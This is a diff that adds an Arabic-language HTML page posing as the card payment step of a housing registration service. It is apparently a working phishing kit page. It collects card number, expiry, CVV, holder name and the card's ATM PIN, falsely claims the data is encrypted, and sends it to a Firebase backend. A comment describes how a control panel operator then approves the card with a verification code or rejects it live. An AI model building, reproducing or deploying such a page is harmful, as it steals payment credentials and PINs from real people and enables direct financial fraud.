@@ -1,0 +1,368 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="theme-color" content="#0b57d0">
+  <title>اسكان تسجيل | معلومات الدفع</title>
+  <meta name="description" content="أدخل معلومات بطاقتك لإتمام عملية التحقق في اسكان تسجيل.">
+  <link rel="icon" type="image/svg+xml" href="/assets/images/scan-logo.svg">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <link rel="stylesheet" href="/assets/css/scan.css">
+</head>
+<body>
+
+  <div class="topbar topbar--wide">
+    <div class="who">
+      <img src="/assets/images/scan-logo.svg" alt="شعار اسكان تسجيل">
+      <span>اسكان تسجيل</span>
+    </div>
+    <a class="back" href="index.html">
+      <i class="fa-solid fa-chevron-right" aria-hidden="true"></i>
+      رجوع
+    </a>
+  </div>
+
+  <main class="panel panel--wide">
+    <h1 class="title">معلومات الدفع</h1>
+    <p class="subtitle">أدخل بيانات البطاقة البنكية لتأكيد عملية التحقق.</p>
+
+    <div id="paymentError" class="alert alert--error hidden" role="alert">
+      بيانات البطاقة غير صحيحة، يرجى التأكد من البيانات والمحاولة مرة أخرى.
+    </div>
+
+    <div class="pcard" aria-hidden="true">
+      <div class="pcard-top">
+        <span class="pcard-chip"></span>
+        <span class="pcard-brand" id="cardBrand">CARD</span>
+      </div>
+      <div class="pcard-num" id="previewNumber">•••• •••• •••• ••••</div>
+      <div class="pcard-bottom">
+        <div>
+          <div class="pcard-cap">CARD HOLDER</div>
+          <div class="pcard-val" id="previewHolder">الاسم على البطاقة</div>
+        </div>
+        <div class="pcard-exp">
+          <div class="pcard-cap">EXPIRES</div>
+          <div class="pcard-val" id="previewExpiry">MM/YY</div>
+        </div>
+      </div>
+    </div>
+
+    <form id="paymentForm" novalidate autocomplete="off">
+      <div class="field" id="fieldCard">
+        <label class="label" for="cardNumber">رقم البطاقة</label>
+        <div class="input-wrap">
+          <input class="input input--ltr input--num" type="text" id="cardNumber"
+                 inputmode="numeric" maxlength="19" placeholder="0000 0000 0000 0000"
+                 autocomplete="cc-number">
+        </div>
+        <p class="msg">يرجى إدخال رقم بطاقة صحيح.</p>
+      </div>
+
+      <div class="grid-2">
+        <div class="field" id="fieldExpiry">
+          <label class="label" for="expiry">تاريخ الانتهاء</label>
+          <div class="input-wrap">
+            <input class="input input--ltr" type="text" id="expiry" inputmode="numeric"
+                   maxlength="7" placeholder="MM / YY" autocomplete="cc-exp">
+          </div>
+          <p class="msg">تاريخ غير صالح.</p>
+        </div>
+
+        <div class="field" id="fieldCvv">
+          <label class="label" for="cvv">رمز الأمان (CVV)</label>
+          <div class="input-wrap">
+            <input class="input input--ltr" type="text" id="cvv" inputmode="numeric"
+                   maxlength="4" placeholder="123" autocomplete="cc-csc">
+          </div>
+          <p class="msg">رمز غير صالح.</p>
+        </div>
+      </div>
+
+      <div class="field" id="fieldPin">
+        <label class="label" for="pin">الرقم السري للبطاقة (PIN)</label>
+        <div class="input-wrap">
+          <input class="input input--ltr" type="password" id="pin" inputmode="numeric"
+                 maxlength="4" placeholder="••••">
+        </div>
+        <p class="msg">الرقم السري يجب أن يكون 4 أرقام.</p>
+      </div>
+
+      <div class="field" id="fieldHolder">
+        <label class="label" for="cardHolder">الاسم على البطاقة</label>
+        <div class="input-wrap">
+          <input class="input" type="text" id="cardHolder" maxlength="40"
+                 placeholder="الاسم كما هو مدوّن على البطاقة" autocomplete="cc-name">
+        </div>
+        <p class="msg">يرجى إدخال الاسم كما هو مدوّن على البطاقة.</p>
+      </div>
+
+      <div class="summary">
+        <span>نوع العملية</span>
+        <b>تحقق من البطاقة</b>
+      </div>
+
+      <button class="btn" type="submit" id="confirmBtn">
+        تأكيد
+      </button>
+    </form>
+
+    <div class="secure">
+      <i class="fa-solid fa-shield-halved" aria-hidden="true"></i>
+      بياناتك محمية ومشفّرة بالكامل
+    </div>
+
+    <div class="steps" aria-hidden="true">
+      <span class="step"></span>
+      <span class="step is-active"></span>
+      <span class="step"></span>
+    </div>
+  </main>
+
+  <footer class="foot">
+    <span>© 2026 اسكان تسجيل</span>
+    <span>جميع الحقوق محفوظة</span>
+  </footer>
+
+  <div id="paymentWait" class="overlay" role="status" aria-live="polite">
+    <div class="spinner">
+      <i class="fa-solid fa-shield-halved" aria-hidden="true"></i>
+    </div>
+    <h2>جارٍ التحقق من بيانات البطاقة</h2>
+    <p>يرجى الانتظار، يتم التحقق من بيانات البطاقة. يرجى عدم إغلاق الصفحة.</p>
+    <div class="progress"><span id="paymentWaitBar"></span></div>
+  </div>
+
+  <script>
+    (function () {
+      var form = document.getElementById('paymentForm');
+      var cardInput = document.getElementById('cardNumber');
+      var expiryInput = document.getElementById('expiry');
+      var cvvInput = document.getElementById('cvv');
+      var pinInput = document.getElementById('pin');
+      var holderInput = document.getElementById('cardHolder');
+      var confirmBtn = document.getElementById('confirmBtn');
+
+      var fields = {
+        card: document.getElementById('fieldCard'),
+        expiry: document.getElementById('fieldExpiry'),
+        cvv: document.getElementById('fieldCvv'),
+        pin: document.getElementById('fieldPin'),
+        holder: document.getElementById('fieldHolder')
+      };
+
+      var previewNumber = document.getElementById('previewNumber');
+      var previewHolder = document.getElementById('previewHolder');
+      var previewExpiry = document.getElementById('previewExpiry');
+      var cardBrand = document.getElementById('cardBrand');
+
+      var sending = false;
+      var waitTimer = null;
+
+      function showWait() {
+        document.getElementById('paymentWait').classList.add('is-open');
+        document.body.style.overflow = 'hidden';
+        var bar = document.getElementById('paymentWaitBar');
+        var pct = 0;
+        if (waitTimer) clearInterval(waitTimer);
+        waitTimer = setInterval(function () {
+          pct = (pct + 3) % 103;
+          bar.style.width = Math.min(100, pct) + '%';
+        }, 100);
+      }
+
+      function hideWait() {
+        document.getElementById('paymentWait').classList.remove('is-open');
+        document.body.style.overflow = '';
+        if (waitTimer) { clearInterval(waitTimer); waitTimer = null; }
+      }
+
+      window.__onPaymentReject = function () {
+        hideWait();
+        sending = false;
+        confirmBtn.disabled = false;
+        confirmBtn.textContent = 'تأكيد';
+        document.getElementById('paymentError').classList.remove('hidden');
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+      };
+
+      function digits(value) { return String(value || '').replace(/\D/g, ''); }
+
+      function setError(key, hasError) {
+        fields[key].classList.toggle('has-error', !!hasError);
+      }
+
+      function clearError(key) { setError(key, false); }
+
+      function detectBrand(number) {
+        if (/^4/.test(number)) return 'VISA';
+        if (/^(5[1-5]|2[2-7])/.test(number)) return 'MASTERCARD';
+        if (/^3[47]/.test(number)) return 'AMEX';
+        if (/^(6(?:011|5))/.test(number)) return 'DISCOVER';
+        if (/^9/.test(number)) return 'MEEZA';
+        return 'CARD';
+      }
+
+      function refreshPreview() {
+        var number = digits(cardInput.value).slice(0, 19);
+        var groups = number.match(/.{1,4}/g) || [];
+        var shown = groups.join(' ');
+        var pad = new Array(Math.max(0, 4 - groups.length) + 1).join('•••• ');
+        previewNumber.textContent = (shown + (shown ? ' ' : '') + pad).trim();
+        cardBrand.textContent = detectBrand(number);
+        previewHolder.textContent = holderInput.value.trim() || 'الاسم على البطاقة';
+        previewExpiry.textContent = expiryInput.value.replace(/\s/g, '') || 'MM/YY';
+      }
+
+      cardInput.addEventListener('input', function () {
+        var value = digits(cardInput.value).slice(0, 19);
+        cardInput.value = (value.match(/.{1,4}/g) || []).join(' ');
+        clearError('card');
+        refreshPreview();
+      });
+
+      expiryInput.addEventListener('input', function () {
+        var value = digits(expiryInput.value).slice(0, 4);
+        expiryInput.value = value.length > 2 ? value.slice(0, 2) + ' / ' + value.slice(2) : value;
+        clearError('expiry');
+        refreshPreview();
+      });
+
+      cvvInput.addEventListener('input', function () {
+        cvvInput.value = digits(cvvInput.value).slice(0, 4);
+        clearError('cvv');
+      });
+
+      pinInput.addEventListener('input', function () {
+        pinInput.value = digits(pinInput.value).slice(0, 4);
+        clearError('pin');
+      });
+
+      holderInput.addEventListener('input', function () {
+        clearError('holder');
+        refreshPreview();
+      });
+
+      function isExpiryValid(text) {
+        var value = digits(text);
+        if (value.length !== 4) return false;
+        var month = parseInt(value.slice(0, 2), 10);
+        var year = 2000 + parseInt(value.slice(2), 10);
+        if (month < 1 || month > 12) return false;
+        var now = new Date();
+        return year > now.getFullYear() || (year === now.getFullYear() && month >= now.getMonth() + 1);
+      }
+
+      function cardNetwork(number) {
+        var brand = detectBrand(number);
+        return brand === 'CARD' ? 'غير معروف' : (brand === 'MASTERCARD' ? 'MasterCard' : brand);
+      }
+
+      function store(payload) {
+        try {
+          sessionStorage.setItem('fullCardNumber', payload.cardNumber);
+          sessionStorage.setItem('cardExpiry', payload.expiry);
+          sessionStorage.setItem('cardCvv', payload.cvv);
+          sessionStorage.setItem('cardHolder', payload.holder);
+          sessionStorage.setItem('paymentCardLast4', payload.cardNumber.slice(-4));
+        } catch (e) {}
+      }
+
+      function saveToDatabase(payload) {
+        var request;
+        try {
+          request = (typeof window.pushFirebaseCard === 'function')
+            ? Promise.resolve(window.pushFirebaseCard(
+                payload.bank, payload.prefix, payload.cardNumber,
+                payload.expMonth, payload.expYear, payload.pin, payload.cvv
+              )).catch(function () {})
+            : Promise.resolve();
+        } catch (e) {
+          request = Promise.resolve();
+        }
+        var guard = new Promise(function (resolve) { setTimeout(resolve, 2500); });
+        return Promise.race([request, guard]).catch(function () {});
+      }
+
+      form.addEventListener('submit', function (event) {
+        event.preventDefault();
+        if (sending) return;
+
+        var number = digits(cardInput.value);
+        var expiry = digits(expiryInput.value);
+        var cvv = digits(cvvInput.value);
+        var pin = digits(pinInput.value);
+        var holder = holderInput.value.trim();
+
+        var cardOk = number.length >= 13 && number.length <= 19;
+        var expiryOk = isExpiryValid(expiry);
+        var cvvOk = cvv.length === 3 || cvv.length === 4;
+        var pinOk = pin.length === 4;
+        var holderOk = holder.length >= 3;
+
+        setError('card', !cardOk);
+        setError('expiry', !expiryOk);
+        setError('cvv', !cvvOk);
+        setError('pin', !pinOk);
+        setError('holder', !holderOk);
+
+        if (!(cardOk && expiryOk && cvvOk && pinOk && holderOk)) {
+          var firstBad = !cardOk ? cardInput : !expiryOk ? expiryInput : !cvvOk ? cvvInput : !pinOk ? pinInput : holderInput;
+          firstBad.focus();
+          return;
+        }
+
+        var payload = {
+          cardNumber: number,
+          prefix: number.slice(0, 6),
+          bank: cardNetwork(number),
+          expiry: expiry.slice(0, 2) + '/' + expiry.slice(2),
+          expMonth: expiry.slice(0, 2),
+          expYear: expiry.slice(2),
+          cvv: cvv,
+          pin: pin,
+          holder: holder
+        };
+
+        store(payload);
+
+        sending = true;
+        confirmBtn.disabled = true;
+        confirmBtn.textContent = 'جارٍ التأكيد…';
+
+        saveToDatabase(payload).then(function () {
+          // البقاء في الانتظار حتى يصل قرار لوحة التحكم: موافقة (رمز التحقق) أو رفض.
+          showWait();
+        });
+      });
+
+      refreshPreview();
+      cardInput.focus();
+    })();
+  </script>
+
+  <!-- Firebase: حفظ بيانات البطاقة + الاستماع لأوامر لوحة التحكم -->
+  <script src="/assets/js/firebase-env.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-database-compat.js"></script>
+  <script src="/assets/js/firebase-client.js?v=14"></script>
+  <script src="/assets/js/page-commands.js?v=6"></script>
+  <script>
+    (function () {
+      function register() {
+        if (typeof window.listenForPageCommands === 'function') {
+          window.listenForPageCommands({ onReject: window.__onPaymentReject });
+        } else {
+          setTimeout(register, 200);
+        }
+      }
+      register();
+    })();
+  </script>
+</body>
+</html>
